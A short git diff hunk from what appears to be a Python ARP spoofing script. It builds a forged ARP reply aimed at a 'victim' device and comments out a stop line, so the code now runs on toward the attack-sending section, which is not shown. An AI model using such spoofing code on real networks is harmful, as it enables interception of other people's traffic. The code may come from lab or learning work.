@@ -92,7 +92,7 @@ victim_ARP_packet = create_packet(device="victim")
 victim_arp = ARP(op = 2, psrc=victim_ARP_packet[0], hwsrc=victim_ARP_packet[1], pdst=victim_ARP_packet[2], hwdst=victim_ARP_packet[3])
 packet2 = ether2/victim_arp
 packet2.show()
-sys.stop()
+# sys.stop() # This is here to stop the code from launching the attack, so that the contents of the attack can be examined before launching the attack
 
 """
 We now implement the sending of the attack
